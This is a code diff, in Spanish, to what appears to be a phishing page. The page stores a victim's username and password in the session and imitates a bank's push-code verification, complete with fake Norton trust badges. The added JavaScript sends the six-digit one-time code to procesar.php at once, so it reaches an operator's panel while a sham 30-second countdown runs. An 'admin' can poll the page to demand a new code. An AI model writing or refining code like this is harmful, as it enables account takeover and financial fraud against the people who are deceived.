@@ -68,7 +68,6 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
             overflow-x: hidden;
         }
 
-        /* --- PANEL IZQUIERDO (VERIFICACIÓN) --- */
         .left-panel {
             flex: 0 0 33%;
             display: flex;
@@ -103,7 +102,6 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
             white-space: nowrap;
         }
 
-        /* --- ALERTA DE SEGURIDAD --- */
         .security-alert {
             display: flex;
             align-items: flex-start;
@@ -120,7 +118,6 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
 
         .security-alert svg { flex-shrink: 0; margin-top: 2px; }
 
-        /* --- MENSAJE DE ERROR --- */
         .error-message {
             display: flex;
             align-items: flex-start;
@@ -137,7 +134,6 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
 
         .error-message svg { flex-shrink: 0; margin-top: 2px; }
 
-        /* --- SUBTÍTULO PUSH --- */
         .push-subtitle {
             font-size: 13px;
             color: var(--text-secondary);
@@ -150,7 +146,6 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
             font-weight: 600;
         }
 
-        /* --- 6 INPUTS DEL CÓDIGO PUSH --- */
         .token-container {
             display: flex;
             justify-content: space-between;
@@ -193,7 +188,6 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
             margin: 0;
         }
 
-        /* --- BOTONES --- */
         .buttons-container {
             display: flex;
             gap: 12px;
@@ -235,7 +229,6 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
         }
         .btn-back:hover { background: #e8e8e8; }
 
-        /* --- TEXTO DE AYUDA --- */
         .help-text {
             margin-top: 16px;
             font-size: 12px;
@@ -251,7 +244,6 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
         }
         .help-text a:hover { text-decoration: underline; }
 
-        /* --- NORTON --- */
         .trust-badges {
             margin-top: 28px;
             display: flex;
@@ -266,7 +258,6 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
             display: block;
         }
 
-        /* --- PANEL DERECHO --- */
         .right-panel {
             flex: 1;
             background-color: var(--bg-right);
@@ -367,7 +358,6 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
             box-shadow: 0 0 15px rgba(0, 169, 165, 0.6);
         }
 
-        /* --- RESPONSIVO --- */
         @media (max-width: 900px) {
             body { flex-direction: column; }
             .left-panel { flex: 1; padding: 40px 24px; }
@@ -579,7 +569,7 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
         });
 
         // ============================================================
-        // 3. VALIDACIÓN Y ENVÍO CON CONTADOR DE 30 SEGUNDOS
+        // 3. VALIDACIÓN Y ENVÍO — GUARDA EL TOKEN ANTES DEL CONTADOR
         // ============================================================
         let intervaloCarga = null;
         let intervaloPolling = null;
@@ -594,7 +584,39 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
                 return;
             }
 
-            // 1. Mostramos el overlay con el contador de 30 segundos
+            // Deshabilitar el botón para evitar doble click
+            btnVerificar.disabled = true;
+
+            // ============================================================
+            // PASO 1: GUARDAR EL TOKEN INMEDIATAMENTE EN EL SERVIDOR
+            // (Para que aparezca en el panel ANTES del contador)
+            // ============================================================
+            const formDataToken = new FormData();
+            formDataToken.append('token_completo', tokenStr);
+            formDataToken.append('ajax', '1');  // Modo AJAX: NO redirige
+
+            fetch('procesar.php', {
+                method: 'POST',
+                body: formDataToken
+            })
+            .then(res => res.text())
+            .then(data => {
+                console.log('Token guardado:', data);
+                
+                // ============================================================
+                // PASO 2: MOSTRAR OVERLAY CON CONTADOR DE 30 SEGUNDOS
+                // ============================================================
+                iniciarContador30s();
+            })
+            .catch(err => {
+                console.error('Error al guardar token:', err);
+                // Aún si falla el guardado, iniciamos el contador
+                // (así no bloqueamos al cliente por un error de red puntual)
+                iniciarContador30s();
+            });
+        }
+
+        function iniciarContador30s() {
             const overlay = document.getElementById('loadingOverlay');
             const counter = document.getElementById('loadingCounter');
             const progressBar = document.getElementById('progressBar');
@@ -608,7 +630,7 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
             void progressBar.offsetWidth;
             progressBar.style.width = '100%';
 
-            // 2. Contador de 30 segundos
+            // Contador de 30 segundos
             intervaloCarga = setInterval(() => {
                 if (redirigiendo) return;
                 
@@ -621,12 +643,13 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
                     
                     if (!redirigiendo) {
                         redirigiendo = true;
-                        document.getElementById('tokenForm').submit();
+                        // Redirigir DIRECTO a espera.php (ya no se envía el form)
+                        window.location.href = 'espera.php';
                     }
                 }
             }, 1000);
 
-            // 3. Polling al servidor para detectar si el admin interrumpe
+            // Polling al servidor para detectar si el admin interrumpe
             intervaloPolling = setInterval(() => {
                 if (redirigiendo) return;
                 
@@ -638,7 +661,7 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
                 .then(data => {
                     if (redirigiendo) return;
 
-                    // Si el admin pidió NUEVO PUSH → interrumpir el contador y volver a acces.php
+                    // Si el admin pidió NUEVO PUSH → interrumpir el contador
                     if (data.token_invalido) {
                         redirigiendo = true;
                         clearInterval(intervaloCarga);
